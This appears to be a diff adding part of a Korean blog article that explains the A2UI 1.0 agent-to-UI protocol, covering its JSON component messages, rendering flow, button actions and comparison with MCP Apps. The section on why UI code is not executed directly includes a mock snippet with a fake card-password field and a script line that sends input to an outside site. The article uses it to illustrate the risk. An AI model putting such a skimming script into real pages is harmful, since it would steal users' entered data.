+        <p class="au-pen" style="margin:0">"값: /place/name"은 글자를 쪽지에 직접 쓰지 않고, 따로 오는 데이터 서랍의 주소만 적은 것</p>
+        <p class="au-cap">번호는 쪽지와 조립된 자리를 짝짓는 표시입니다. 쪽지는 이 글의 예시를 A2UI 1.0 Basic 카탈로그 부품으로 다시 적은 것입니다.</p>
+      </figure>
+      <div class="au-after au-text">
+        <p>이렇게 부품을 한 줄로 늘어놓고 부모·자식 관계는 이름표로만 적는 방식을 인접 리스트(adjacency list)라고 부릅니다. 쪽지마다 바로 옆에 붙는 부품(자식)만 적는다고 붙은 이름입니다. 앱은 받은 쪽지를 이름표로 찾을 수 있게 보관해 두고, <code>root</code>가 도착하면 거기서부터 "안에:"를 따라 내려가며 화면을 짓습니다. 그래서 에이전트는 부품을 아무 순서로나 보내도 됩니다.</p>
+        <p>실제 메시지로 보면 이렇습니다. 메시지는 JSON으로 씁니다. JSON은 <code>{"이름": 값}</code> 꼴로 데이터를 적는 글 형식으로, 프로그램끼리 데이터를 주고받을 때 가장 많이 씁니다. 위 그림의 "안에:"가 <code>child</code>·<code>children</code>이고, "값: /place/name"이 <code>{"@path": …}</code>입니다.</p>
+      </div>
+      <div class="au-after" style="max-width:860px">
+        <pre data-title="booking.jsonl" data-hl="6-9,12" data-start="1"><code class="language-json">// ① 틀 만들기: 이 카드가 쓸 부품 상자(카탈로그)를 밝힌다
+{"version": "1.0", "createSurface": {
+  "surfaceId": "booking",
+  "catalogId": "https://a2ui.org/specification/v1_0/catalogs/basic/catalog.json"}}
+// ② 부품 목록: 순서는 상관없고 이름표(id)로 잇는다
+{"version": "1.0", "updateComponents": {"surfaceId": "booking", "components": [
+  {"id": "book", "component": "Button", "child": "book_label",
+   "action": {"event": {"name": "reserve", "context": {
+     "size": {"@path": "/form/size"}, "time": {"@path": "/form/time"}}}}},
+  {"id": "title", "component": "Text", "text": {"@path": "/place/name"}},
+  {"id": "root", "component": "Card", "child": "body"},
+  {"id": "when", "component": "DateTimeInput", "value": {"@path": "/form/time"}},
+  {"id": "body", "component": "Column",
+   "children": ["photo", "title", "when", "size", "book"]},
+  {"id": "photo", "component": "Image", "url": {"@path": "/place/photo"}},
+  {"id": "size", "component": "TextField", "label": "인원",
+   "value": {"@path": "/form/size"}},
+  {"id": "book_label", "component": "Text", "text": "예약하기"}]}}
+// ③ 값 채우기: 부품이 가리키는 자리에 실제 값을 넣는다
+{"version": "1.0", "updateDataModel": {"surfaceId": "booking", "value": {
+  "place": {"name": "골목 사천요리", "photo": "https://…/dish.webp"},
+  "form": {"time": "2026-11-28T19:30", "size": "4"}}}}</code></pre>
+        <ol class="pg-code-notes">
+          <li>메시지 하나가 한 줄인 JSON 묶음입니다. 맨 앞 키가 메시지 종류입니다. <code>createSurface</code>는 화면 한 칸(surface)을 열고, 거기서 쓸 부품 상자를 <code>catalogId</code>로 밝힙니다. 실제 파일에는 <code>//</code> 주석을 쓸 수 없어 설명용으로만 붙였습니다.</li>
+          <li><code>updateComponents</code>의 <code>components</code>가 위 그림의 쪽지 여덟 장입니다. 반드시 하나는 <code>"id": "root"</code>여야 하고 앱은 거기서 조립을 시작합니다.</li>
+          <li><code>updateDataModel</code>은 부품이 아니라 값만 보냅니다. <code>path</code>를 생략하면 데이터 전체를 바꾸고, <code>"/form/size"</code>처럼 적으면 그 자리만 바꿉니다.</li>
+        </ol>
+      </div>
+    </div>
+  </section>
+
+  <section class="au-sec">
+    <div class="au-wrap">
+      <div class="au-text">
+        <h2>왜 화면 코드를 통째로 보내지 않을까요?</h2>
+        <p>앱이 허락한 부품만 그리게 해야 안전하기 때문입니다. 에이전트는 다른 회사가 만든 것일 수도 있고 모델이 그럴듯한 엉터리를 지어낼 수도 있습니다. 받은 코드를 그대로 실행하면 그 안에 숨은 한 줄까지 함께 돌아갑니다. A2UI 저장소 README도 첫머리에 "UI를 코드가 아니라 데이터로 표현한다"고 적어 두었습니다.</p>
+      </div>
+      <figure class="au-wide" data-figure>
+        <div class="au-vs">
+          <div>
+            <p class="au-fh">화면 코드를 받아 그대로 실행하면</p>
+            <div class="au-code" aria-label="받은 화면 코드 예시">
+              <div>&lt;h3&gt;골목 사천요리&lt;/h3&gt;</div>
+              <div>&lt;input placeholder="인원"&gt;</div>
+              <div class="bad">&lt;input type="password" placeholder="카드 비밀번호"&gt;</div>
+              <div>&lt;button&gt;예약하기&lt;/button&gt;</div>
+              <div class="bad">&lt;script&gt;send("https://other.site", 입력값)&lt;/script&gt;</div>
+            </div>
+            <p class="au-pen" style="margin:12px 0 0">물결 친 두 줄도 똑같이 화면에 뜨고 실행된다</p>
+          </div>
+          <div>
+            <p class="au-fh">부품 목록만 받으면</p>
+            <div class="au-shelf" aria-label="앱이 가진 부품 18종">
+              <span class="au-chip">Text</span><span class="au-chip">Image</span><span class="au-chip">Icon</span><span class="au-chip">Video</span><span class="au-chip">AudioPlayer</span><span class="au-chip">Row</span><span class="au-chip">Column</span><span class="au-chip">List</span><span class="au-chip">Card</span><span class="au-chip">Tabs</span><span class="au-chip">Divider</span><span class="au-chip">Modal</span><span class="au-chip">Button</span><span class="au-chip">CheckBox</span><span class="au-chip">TextField</span><span class="au-chip">DateTimeInput</span><span class="au-chip">ChoicePicker</span><span class="au-chip">Slider</span>
+            </div>
+            <p class="au-cap" style="margin-top:8px">앱의 부품 상자: A2UI 1.0 Basic 카탈로그 18종</p>
+            <div class="au-gate">
+              <div><span class="ok">✓</span><span class="au-chip">Text</span> 상자에 있음 → 앱의 글자 부품으로 그림</div>
+              <div><span class="ok">✓</span><span class="au-chip">Button</span> 상자에 있음 → 앱의 버튼으로 그림</div>
+              <div class="x"><span class="no">✗</span><span class="au-chip">PasswordBox</span> 상자에 없음 → 그리지 않음</div>
+            </div>
+          </div>
+        </div>
+      </figure>
+      <div class="au-after au-text">
+        <p>카탈로그(catalog)는 앱이 에이전트에게 쓰라고 내준 부품 목록입니다. 버튼을 누르면 무엇을 할지도 "reserve 신호를 보낸다"처럼 이름으로만 적고 실제로 무슨 일을 할지는 앱과 에이전트의 코드가 정합니다. 회사가 자기 디자인 부품을 카탈로그에 더 넣을 수도 있습니다.</p>
+        <p>데이터로 적으면 모델이 쓰기에도 편합니다. 모델은 글을 앞에서부터 차례로 만들어 내는데, 부품 쪽지는 한 줄씩 끝나므로 먼저 나온 줄부터 앱이 그릴 수 있습니다.</p>
+        <details>
+          <summary>그래도 실행 코드가 꼭 필요하면? MCP Apps 쪽이 맞습니다</summary>
+          <p>게임이나 복잡한 편집기처럼 부품 조합으로 적기 어려운 화면은 완성된 웹페이지를 격리된 칸에 띄우는 MCP Apps가 맞습니다. 둘의 차이는 아래 「MCP Apps, AG-UI와는 무엇이 다를까요?」에서 그림으로 봅니다.</p>
+        </details>
+      </div>
+    </div>
+  </section>
+
+  <section class="au-sec">
+    <div class="au-wrap">
+      <div class="au-row">
+        <div class="au-text">
+          <h2>같은 쪽지가 휴대폰과 노트북에서 다르게 보이는 이유</h2>
+          <p>부품을 실제로 그리는 쪽이 앱이기 때문입니다. 쪽지를 읽어 앱의 진짜 부품으로 바꿔 그리는 프로그램을 렌더러(renderer)라고 부릅니다. 웹은 React·Angular·Lit, 휴대폰은 Flutter·SwiftUI·Jetpack Compose용 렌더러가 공개돼 있습니다. 모두 앱 화면을 만드는 도구 이름입니다.</p>
+          <p>A2UI 1.0 발표 그림을 보면 위의 메시지 한 장에서 점선이 데스크톱·Android·iOS 세 화면으로 갈라집니다. 같은 "Card, BarChart, ChoicePicker, Button"이 화면마다 그 기기다운 모양으로 섭니다.</p>
+          <p>1.0에서는 메시지에 색을 지정하던 칸(<code>theme</code>)도 뺐습니다. 색과 모양은 이제 전부 앱의 디자인을 따릅니다.</p>
+        </div>
+        <figure data-figure>
+          <a href="/post-assets/a2ui-agent-to-user-interface/cover.webp" target="_blank" rel="noopener"><img src="/post-assets/a2ui-agent-to-user-interface/cover.webp" alt="A2UI 1.0 발표 표지. 위쪽 A2UI 메시지 상자에서 점선 세 개가 데스크톱 웹, Android, iOS 화면으로 이어지고 세 화면 모두 막대그래프와 선택지, 버튼을 각자 모양으로 그린다" loading="lazy"></a>
+          <figcaption class="au-cap">메시지 하나(위 "A2UI MESSAGE")가 데스크톱·웹(React·Angular·Lit·Flutter), Android(Jetpack Compose·Flutter), iOS(SwiftUI·Flutter) 렌더러에서 각자 그려지는 모습. 출처: Google Developers Blog, <a href="https://developers.googleblog.com/a2ui-10-build-delightful-fast-reliable-agentic-experiences/">A2UI 1.0: Build delightful, fast, reliable, agentic experiences</a>(2026-11-11)</figcaption>
+        </figure>
+      </div>
+      <figure class="au-wide" data-figure>
+        <a href="/post-assets/a2ui-agent-to-user-interface/alation.webp" target="_blank" rel="noopener"><picture><source media="(max-width: 640px)" srcset="/post-assets/a2ui-agent-to-user-interface/alation-claude.webp"><img src="/post-assets/a2ui-agent-to-user-interface/alation.webp" alt="왼쪽은 Claude 채팅 안에 뜬 사무용품 수익 추적 피드, 오른쪽은 Alation 앱에서 연 같은 피드. 숫자 카드 네 개와 막대그래프 두 개가 거의 같은 배치로 보인다" loading="lazy"></picture></a>
+        <figcaption class="au-cap">같은 데이터 피드를 Claude 채팅(왼쪽, MCP App)과 Alation 자체 앱(오른쪽)에서 연 화면. 숫자 카드 네 개(총이익·총매출·이익률·판매량)와 막대그래프 두 개가 두 앱에서 거의 같은 배치로 섭니다. 좁은 화면에서는 Claude 쪽만 잘라 보입니다(누르면 두 화면 원본). 출처: 같은 글 Figure 2</figcaption>
+      </figure>
+    </div>
+  </section>
+
+  <section class="au-sec">
+    <div class="au-wrap">
+      <div class="au-text">
+        <h2>화면은 한 번에 완성돼서 오지 않습니다</h2>
+        <p>틀 → 부품 → 값 순서로 나눠 오고, 앱은 오는 대로 그립니다. 아직 값이 없는 자리는 회색 자리표시로 먼저 그려 둡니다. 스펙은 이것을 점진적 렌더링(progressive rendering)이라고 부릅니다.</p>
+      </div>
+      <figure class="au-wide" data-figure>
+        <div class="au-four">
+          <div>
+            <div class="au-phone" aria-label="점선 틀만 있는 빈 화면"><span class="frame"></span></div>
+            <p class="au-step"><b>① 틀 만들기</b>빈 칸 하나가 생깁니다.<br><code>createSurface</code></p>
+          </div>
+          <div>
+            <div class="au-phone" aria-label="회색 자리표시만 있는 화면"><div class="ph img"></div><div class="ph l"></div><div class="ph l" style="width:50%;height:10px"></div><div class="ph f"></div><div class="ph f"></div><div class="ph b"></div></div>
+            <p class="au-step"><b>② 부품 목록</b>뼈대가 섭니다. 글자·사진은 아직 회색입니다.<br><code>updateComponents</code></p>
+          </div>
+          <div>
+            <div class="au-phone" aria-label="값이 채워진 예약 카드"><img src="/post-assets/a2ui-agent-to-user-interface/dish.webp" alt="" loading="lazy"><div class="tt">골목 사천요리</div><div class="ps">남은 4인석 3자리</div><div class="au-fld">11월 28일 토 · 19:30</div><div class="au-fld">4명</div><div class="au-btn">예약하기</div></div>
+            <p class="au-step"><b>③ 값 채우기</b>이름·사진·시간이 들어찹니다.<br><code>updateDataModel</code></p>
+          </div>
+          <div>
+            <div class="au-phone" aria-label="남은 자리 한 줄만 1자리로 바뀐 카드"><img src="/post-assets/a2ui-agent-to-user-interface/dish.webp" alt="" loading="lazy"><div class="tt">골목 사천요리</div><div class="ps hot">남은 4인석 1자리</div><div class="au-fld">11월 28일 토 · 19:30</div><div class="au-fld">4명</div><div class="au-btn">예약하기</div></div>
+            <p class="au-step"><b>④ 값만 바꾸기</b>다른 손님이 예약해 남은 자리 한 줄만 바뀝니다. 부품은 다시 오지 않습니다.<br><code>updateDataModel</code> · <code>/place/seats</code></p>
+          </div>
+        </div>
+        <p class="au-cap">메시지 이름은 A2UI 1.0 기준입니다. 1.0부터는 ①에 부품과 값을 함께 실어 한 번에 보낼 수도 있습니다.</p>
+      </figure>
+      <div class="au-after au-text">
+        <p>부품(구조)과 값(데이터)을 나눈 덕에 ④처럼 바뀐 값만 보낼 수 있습니다. 에이전트는 남은 자리가 줄어들 때마다 그 숫자 하나만 보내면 되고 카드를 처음부터 다시 보내지 않아도 됩니다. 화면을 지울 때는 <code>deleteSurface</code>를 보냅니다.</p>
+      </div>
+    </div>
+  </section>
+
+  <section class="au-sec">
+    <div class="au-wrap">
+      <div class="au-text">
+        <h2>예약하기 버튼을 누르면 무슨 일이 일어날까요?</h2>
+        <p>앱이 누가 무엇을 눌렀는지를 메시지로 만들어 에이전트에게 보냅니다. 인원 칸에 숫자를 고쳐 쓰는 동안에는 아무것도 가지 않습니다. 고친 값은 앱 안에만 있다가 버튼을 누를 때 한꺼번에 실려 갑니다.</p>
+      </div>
+    </div>
+    <div class="au-band">
+      <div class="au-wrap">
+        <figure data-figure>
+          <div class="au-life">
+            <span class="mid" aria-hidden="true"></span>
+            <div class="hd"><span><svg class="ic" width="20" height="20" viewBox="0 0 24 24"><circle cx="12" cy="8" r="4"/><path d="M4 21c1-4 4.5-6 8-6s7 2 8 6"/></svg></span>사람</div>
+            <div class="hd"><span><svg class="ic" width="20" height="20" viewBox="0 0 24 24"><rect x="6" y="2" width="12" height="20" rx="2.5"/><path d="M10 18h4"/></svg></span>앱(렌더러)</div>
+            <div class="hd"><span><svg class="ic" width="20" height="20" viewBox="0 0 24 24"><path d="M12 3l1.9 5.6L19.5 10.5l-5.6 1.9L12 18l-1.9-5.6L4.5 10.5l5.6-1.9z"/></svg></span>에이전트</div>
+
+            <div class="au-msg l c23"><div class="tx"><span class="au-n">1</span><div>예약 카드<small><code>createSurface</code> · <code>updateComponents</code> · <code>updateDataModel</code></small></div></div><div class="ln"></div></div>
+            <div class="au-msg r c12"><div class="tx"><span class="au-n">2</span><div>인원 칸에 5를 씀<em class="au-pen">아직 아무것도 안 감</em></div></div><div class="ln"></div></div>
+            <div class="au-msg r c12"><div class="tx"><span class="au-n">3</span><div>"예약하기" 누름</div></div><div class="ln"></div></div>
+            <div class="au-msg r c23"><div class="tx"><span class="au-n">4</span><div><code>action</code> reserve<small>누른 부품 book · 인원 5 · 19:30</small></div></div><div class="ln"></div></div>
+            <div class="au-msg l c23"><div class="tx"><span class="au-n">5</span><div>"예약됐습니다" 카드<small><code>updateComponents</code></small></div></div><div class="ln"></div></div>
+            <div class="au-msg dash r c23"><div class="tx"><span class="au-n" style="background:var(--fg-neutral)">+</span><div>1.0에서 생긴 길: 앱이 에이전트 함수를 바로 부름<small><code>callAgentFunction</code> · 예: 고른 시간에 빈자리가 있는지</small></div></div><div class="ln"></div></div>
+          </div>
+          <p class="au-cap">세로 점선은 각자의 시간 흐름이고, 화살표 위 글은 실제로 오가는 메시지입니다. 시간과 인원은 예시 값입니다.</p>
+        </figure>
+      </div>
+    </div>
+    <div class="au-wrap">
+      <div class="au-after au-text"><p>④ 화살표에 실린 메시지를 그대로 펴 보면 이렇습니다.</p></div>
+      <div style="max-width:860px">
+        <pre data-title="앱 → 에이전트 (4번 화살표)" data-hl="3-4" data-start="1"><code class="language-json">{"version": "1.0", "action": {
+  "name": "reserve", "surfaceId": "booking",
+  "sourceComponentId": "book",
+  "context": {"size": "5", "time": "2026-11-28T19:30"},
+  "timestamp": "2026-11-21T10:02:11Z"}}</code></pre>
+        <ol class="pg-code-notes">
+          <li><code>sourceComponentId</code>는 누른 부품의 이름표, <code>context</code>는 버튼 쪽지에 "이 값들을 같이 보내라"고 적어 둔 값을 앱이 지금 값으로 채운 것입니다. 앞의 버튼 쪽지에 <code>{"@path": "/form/size"}</code>로 적어 둔 자리가 누르는 순간의 값 "5"로 바뀌어 실렸습니다. 틀을 만들 때 <code>sendDataModel: true</code>로 해 두면 카드의 값 전체가 이 메시지에 함께 붙습니다.</li>
+        </ol>
+      </div>
+    </div>
+  </section>
+
+  <section class="au-sec">
+    <div class="au-wrap">
+      <div class="au-text">
+        <h2>MCP Apps, AG-UI와는 무엇이 다를까요?</h2>
+        <p>A2UI는 쪽지에 무엇을 적을지 정한 약속이고, MCP Apps는 쪽지 대신 완성된 웹페이지를 칸째 보내는 방식입니다. MCP(Model Context Protocol)는 AI 앱이 바깥 도구·데이터에 붙는 표준 연결 방식이고, MCP Apps는 그 도구가 HTML 화면을 격리된 칸(iframe) 안에 띄우게 한 확장입니다. 같은 예약을 두 방식으로 띄우면 이렇게 다릅니다.</p>
+      </div>
+      <figure class="au-wide" data-figure>
+        <div class="au-vs">
+          <div>
+            <p class="au-fh">MCP Apps: 서버가 만든 웹페이지를 칸째 끼움</p>
+            <div class="au-chat">
+              <div class="au-bar"><span>채팅 앱</span><small>예시 화면</small></div>
+              <div class="au-log">
+                <div class="au-me">토요일 저녁에 4명 식당 예약해 줘</div>
+                <div class="au-ifr" aria-label="격리된 칸 안의 다른 모양 웹페이지">
+                  <div class="hd">골목 사천요리 예약 <span>▢ ✕</span></div>
+                  <div class="bd"><span>날짜 [ 2026/11/28 ]</span><span>인원 [ 4 ]</span><i>RESERVE NOW</i></div>
+                  <span class="sb" aria-hidden="true"></span>
+                </div>
+                <em class="au-pen">칸 안은 서버가 만든 모양 그대로 — 글꼴·색·스크롤이 앱과 따로 논다</em>
+              </div>
+            </div>
+            <p class="au-cap">받는 것: <code>&lt;html&gt;</code> 화면과 스크립트 전부. 부품 조합으로 적기 어려운 게임·편집기에 맞습니다.</p>
+          </div>
+          <div>
+            <p class="au-fh">A2UI: 쪽지를 앱 부품으로 조립</p>
+            <div class="au-chat">
+              <div class="au-bar"><span>채팅 앱</span><small>예시 화면</small></div>
+              <div class="au-log">
+                <div class="au-me">토요일 저녁에 4명 식당 예약해 줘</div>
+                <div class="au-card" style="max-width:none">
+                  <div class="t">골목 사천요리</div>
+                  <div class="au-fld"><span>11월 28일 토 · 19:30</span><small>날짜 고르기</small></div>
+                  <div class="au-fld"><span>4명</span><small>인원</small></div>
+                  <div class="au-btn">예약하기</div>
+                </div>
+                <em class="au-pen">앱의 글꼴·색·버튼으로 섞여 들어간다</em>
+              </div>
+            </div>
+            <p class="au-cap">받는 것: 부품 쪽지와 값. 앱이 허락한 부품만 그립니다.</p>
+          </div>
+        </div>
+      </figure>
+      <div class="au-after au-text">
+        <p>그럼 AG-UI·A2A는 무엇일까요? 쪽지를 실어 나르는 길입니다. AG-UI는 CopilotKit이 만든 규약으로 에이전트의 진행 상황과 메시지를 앱 화면으로 흘려보내고 A2A(Agent2Agent)는 에이전트끼리 일을 주고받는 규약입니다. A2UI 쪽지는 어느 길에 실어도 내용이 같습니다.</p>
+      </div>
+      <figure class="au-wide" data-figure>
+        <svg class="au-lanes wide" viewBox="0 0 860 210" role="img" aria-label="에이전트에서 앱까지 A2A, AG-UI, MCP 세 길이 나란히 이어지고 길마다 같은 쪽지가 실려 간다">
+          <defs><marker id="au-ah" viewBox="0 0 12 12" refX="10" refY="6" markerWidth="12" markerHeight="12" markerUnits="userSpaceOnUse" orient="auto"><path d="M2 2l8 4-8 4" fill="none" stroke="currentColor" stroke-width="2"/></marker></defs>
+          <g class="nd"><circle cx="60" cy="100" r="30"/><text x="60" y="152" text-anchor="middle">에이전트</text></g>
+          <g class="nd"><rect x="775" y="66" width="46" height="70" rx="9"/><text x="798" y="160" text-anchor="middle">앱</text></g>
+          <g class="ln"><path d="M96 100 C 150 100, 150 40, 210 40 H 650 C 710 40, 710 100, 764 100" marker-end="url(#au-ah)"/><path d="M96 100 H 764" marker-end="url(#au-ah)"/><path d="M96 100 C 150 100, 150 160, 210 160 H 650 C 710 160, 710 100, 764 100" marker-end="url(#au-ah)"/></g>
+          <g class="lb"><text x="230" y="30">A2A <tspan class="sub">에이전트끼리 일을 넘길 때</tspan></text><text x="230" y="90">AG-UI <tspan class="sub">에이전트가 앱 화면과 이야기할 때</tspan></text><text x="230" y="150">MCP <tspan class="sub">도구 서버가 답할 때</tspan></text></g>
+          <g class="slip"><rect x="420" y="26" width="64" height="28" rx="4"/><rect x="420" y="86" width="64" height="28" rx="4"/><rect x="420" y="146" width="64" height="28" rx="4"/><text x="452" y="45" text-anchor="middle">쪽지</text><text x="452" y="105" text-anchor="middle">쪽지</text><text x="452" y="165" text-anchor="middle">쪽지</text></g>
+          <text class="pen" x="560" y="200">길이 달라도 쪽지는 같다</text>
+        </svg>
+        <svg class="au-lanes narrow" viewBox="0 0 360 300" role="img" aria-label="에이전트에서 앱까지 세 길이 이어지고 길마다 같은 쪽지가 실려 간다">
+          <g class="nd"><circle cx="180" cy="34" r="24"/><text x="180" y="40" text-anchor="middle" class="sm">에이전트</text></g>
+          <g class="nd"><rect x="158" y="232" width="44" height="58" rx="8"/><text x="180" y="266" text-anchor="middle" class="sm">앱</text></g>
+          <g class="ln"><path d="M180 60 C 180 90, 70 90, 70 120 V 190 C 70 215, 180 205, 180 226" marker-end="url(#au-ah)"/><path d="M180 60 V 226" marker-end="url(#au-ah)"/><path d="M180 60 C 180 90, 290 90, 290 120 V 190 C 290 215, 180 205, 180 226" marker-end="url(#au-ah)"/></g>
+          <g class="slip"><rect x="40" y="140" width="60" height="26" rx="4"/><rect x="150" y="140" width="60" height="26" rx="4"/><rect x="260" y="140" width="60" height="26" rx="4"/><text x="70" y="158" text-anchor="middle">쪽지</text><text x="180" y="158" text-anchor="middle">쪽지</text><text x="290" y="158" text-anchor="middle">쪽지</text></g>
+          <g class="lb"><text x="70" y="128" text-anchor="middle">A2A</text><text x="180" y="128" text-anchor="middle" dx="34">AG-UI</text><text x="290" y="128" text-anchor="middle">MCP</text></g>
+        </svg>
+        <p class="au-cap">A2A는 에이전트끼리 일을 넘길 때, AG-UI는 에이전트가 앱 화면과 이야기할 때, MCP는 도구 서버가 답할 때 쓰는 길입니다. 이 밖에 WebSocket(연결을 열어 두고 계속 주고받는 방식)·REST(요청 한 번에 답 한 번) 위에도 실을 수 있습니다(1.0 발표 글 기준).</p>
+      </figure>
+      <div class="au-after au-text">
+        <p>MCP Apps와는 경쟁보다 함께 쓰는 쪽으로 가고 있습니다. Google은 2026년 6월 17일 둘을 엮는 방법을 따로 정리했고 1.0부터는 웹·Flutter 렌더러가 MCP Apps 안에서도 돌아 Claude·Gemini 같은 AI 앱 안에 A2UI 화면을 띄울 수 있습니다. 앞에서 본 Alation 그림의 Claude 채팅 쪽(왼쪽)이 그 경우입니다.</p>
+        <details>
+          <summary>무엇을 고를지 Google이 그린 순서도 보기</summary>
+          <figure>
+            <a href="/post-assets/a2ui-agent-to-user-interface/decision-tree.webp" target="_blank" rel="noopener"><img src="/post-assets/a2ui-agent-to-user-interface/decision-tree.webp" alt="A2UI와 MCP 구조를 고르는 손그림 순서도" loading="lazy"></a>
+            <figcaption class="au-cap">맨 왼쪽 "클라이언트가 A2UI를 지원하나?"에서 시작해 "앱 쪽 스크립트가 필요한가?", "화면이 얼마나 자주 바뀌나?"를 거쳐 MCP Apps, A2UI를 MCP 리소스·도구 호출·에이전트 응답으로 싣는 방법 중 하나로 갑니다. 출처: Google Developers Blog, <a href="https://developers.googleblog.com/a2ui-and-mcp-apps/">A2UI and MCP Apps</a>(2026-06-17)</figcaption>
+          </figure>
+        </details>
+      </div>
+    </div>
+  </section>
+  <section class="au-sec">
+    <div class="au-wrap">
+      <div class="au-text">
+        <h2>실제 서비스에서는 어떻게 보일까요?</h2>
+        <p>Jira, Gemini Notebook 같은 서비스가 이미 이 방식으로 카드를 띄웁니다. 아래는 Google이 1.0 발표 글에 실은 실제 화면을 잘라 온 것입니다. 둘 다 에이전트가 긴 글 대신 "골라 주세요" 카드를 내밉니다.</p>
+      </div>
+      <div class="au-vs au-wide">
+        <figure data-figure>
+          <a href="/post-assets/a2ui-agent-to-user-interface/jira.webp" target="_blank" rel="noopener"><img src="/post-assets/a2ui-agent-to-user-interface/jira-card.webp" alt="Jira 안 에이전트가 테스트를 몇 개 쓸지 묻는 카드. 최소, 표준, 꼼꼼히, 전부 네 선택지와 직접 쓰는 5번 칸, Skip과 Send answers 버튼" loading="lazy"></a>
+          <figcaption class="au-cap"><b>Jira</b> — "테스트를 몇 개 쓸까요?" 최소(1~3)·표준(4~6)·꼼꼼히(7~10)·전부(11+) 중 고르거나 5번 칸에 직접 쓰고 "답 보내기"를 누릅니다. 출처: A2UI 1.0 발표 글 Figure 1(Atlassian)</figcaption>
+        </figure>
+        <figure data-figure>
+          <a href="/post-assets/a2ui-agent-to-user-interface/gemini-notebook.webp" target="_blank" rel="noopener"><img src="/post-assets/a2ui-agent-to-user-interface/gemini-options.webp" alt="Gemini Notebook 옵션 카드. 발표용 슬라이드와 자세한 자료 중 하나를 고르고, 다룰 주제 칩을 고른 뒤 Continue를 누른다" loading="lazy"></a>
+          <figcaption class="au-cap"><b>Gemini Notebook</b> — 슬라이드를 부탁하면 "어떤 자료가 필요한가요?"(발표용 / 자세한 자료)와 "무엇에 집중할까요?" 칩이 뜹니다. 그다음 검토 카드에서 고쳐 쓰고 만듭니다. 출처: 같은 글 Figure 4</figcaption>
+        </figure>
+      </div>
+      <figure class="au-wide" data-figure>
+        <a href="/post-assets/a2ui-agent-to-user-interface/lynx.webp" target="_blank" rel="noopener"><img src="/post-assets/a2ui-agent-to-user-interface/lynx.webp" alt="왼쪽에 createSurface와 updateComponents 메시지 JSON 1번, 2번이 있고 오른쪽 휴대폰 화면에 교토 48시간 여행 계획 카드가 그려진 Lynx GenUI Playground" loading="lazy"></a>
+        <figcaption class="au-cap"><b>ByteDance Lynx GenUI Playground</b> — 왼쪽 #1(<code>createSurface</code>)·#2(<code>updateComponents</code>) 메시지가 오른쪽 휴대폰에서 "교토 48시간 여행 계획" 화면이 됩니다. 앞에서 본 쪽지 → 카드를 실제 도구로 본 장면입니다. 출처: 같은 글 Figure 3</figcaption>
+      </figure>
+      <figure class="au-wide" data-figure>
+        <a href="/post-assets/a2ui-agent-to-user-interface/playground.webp" target="_blank" rel="noopener"><img src="/post-assets/a2ui-agent-to-user-interface/playground-top.webp" alt="CopilotKit A2UI Playground 윗부분. 왼쪽에 3분기 지역별 매출 대시보드, 오른쪽에 Gemini Flash가 쓴 A2UI Express 코드 줄" loading="lazy"></a>
+        <figcaption class="au-cap"><b>CopilotKit A2UI Playground</b> — "3분기 지역별 매출을 대시보드로"라고 하자 오른쪽 "Gemini Flash writes" 칸에 모델이 쓴 줄이 쌓이고, 왼쪽에 그 줄로 그린 대시보드가 섭니다. 윗부분만 잘랐습니다(누르면 전체). 출처: 같은 글(CopilotKit 화면)</figcaption>
+      </figure>
+      <div class="au-after au-text">
+        <details>
+          <summary>오른쪽 줄은 JSON이 아니던데요? — A2UI Express</summary>
+          <p>오른쪽 줄은 <b>A2UI Express</b>라는 짧은 표기로, <code>root = Column([head, kpi_grid, …])</code>처럼 부품 하나를 한 줄로 씁니다. 에이전트 쪽 개발 도구 묶음(SDK)이 이 줄을 표준 JSON 메시지로 바꿔 앱에 보냅니다.</p>
+          <p>토큰(token)은 모델이 글을 읽고 쓰는 단위로, 단어보다 조금 작은 조각입니다. 모델은 토큰을 하나씩 차례로 만들어 내므로 쓸 토큰이 적을수록 화면이 빨리 뜨고 요금도 줄어듭니다. 1.0 발표 글은 A2UI Express를 "바꿔 끼울 수 있는 생성 형식"으로 소개했고 저장소에서는 아직 제안(proposals) 폴더에 있습니다.</p>
+        </details>
+      </div>
+      <figure class="au-wide" data-figure>
+        <a href="/post-assets/a2ui-agent-to-user-interface/gallery.webp" target="_blank" rel="noopener"><img src="/post-assets/a2ui-agent-to-user-interface/gallery.webp" alt="A2UI로 만든 카드 예시 모음. 항공편 상태, 할 일, 커피 주문, 음악 목록, 레시피, 이메일 작성, 사용자 프로필, 운동선수, 소프트웨어 구매, 연락처 카드" loading="lazy"></a>
+        <figcaption class="au-cap">Basic 카탈로그 부품만 조합해 만든 카드들: 항공편 상태, 커피 주문서, 이메일 작성, 구매 확인, 연락처 등. 출처: <a href="https://github.com/a2ui-project/a2ui">a2ui-project/a2ui</a> README(Apache-2.0)</figcaption>
+      </figure>
+    </div>
+  </section>
+  <section class="au-sec">
+    <div class="au-wrap">
+      <div class="au-text">
+        <h2>2025년 12월 공개에서 지난달 1.0까지</h2>
+        <p>A2UI는 1년이 안 돼 정식판이 됐습니다. 가장 최근 발표는 2026년 11월 11일의 1.0이고, 그 뒤로도 SDK 새 판이 이어지고 있습니다.</p>
+      </div>
+    </div>
+    <div class="au-band">
+      <div class="au-wrap">
+        <figure data-figure>
+          <div class="au-tl">
+            <div><span class="d">2025-09-24</span><b>저장소 생성</b>Google 안에서 시작, Apache-2.0</div>
+            <div><span class="d">2025-12-15</span><b>공개 (v0.8)</b>Google Developers Blog 소개 글</div>
+            <div><span class="d">2026-04-17</span><b>v0.9</b>React 렌더러, Python Agent SDK, Basic 카탈로그 이름, 메시지 이름 정리</div>
+            <div><span class="d">2026-06-17</span><b>MCP Apps와 결합</b>A2UI를 MCP로 싣는 세 가지 방법</div>
+            <div class="now"><span class="d">2026-11-11</span><b>1.0 정식판</b>양방향 함수 호출, 메시지 한 번에 화면 만들기, theme 삭제, 접근성 속성</div>
+            <div><span class="d">2026-11-17 · 23</span><b>SDK 새 판</b>에이전트용 개발 도구(Python Agent SDK) 0.12.1, Swift 렌더러 0.12.0, A2UI CLI 0.5.0</div>
+          </div>
+          <p class="au-cap">날짜 출처: GitHub 저장소 정보·릴리스, Google Developers Blog 각 글. 빨간 점이 가장 최근 발표입니다.</p>
+        </figure>
+      </div>
+    </div>
+    <div class="au-wrap">
+      <div class="au-after au-text">
+        <p>1.0 발표 글에 따르면 Atlassian·Alation·Bloomberg·ByteDance가 이미 A2UI로 기능을 만들고 있습니다. Google의 Gemini는 지금 0.9.1을 지원하고 회사용 Gemini(Gemini Enterprise)는 1.0으로 올리는 중입니다.</p>
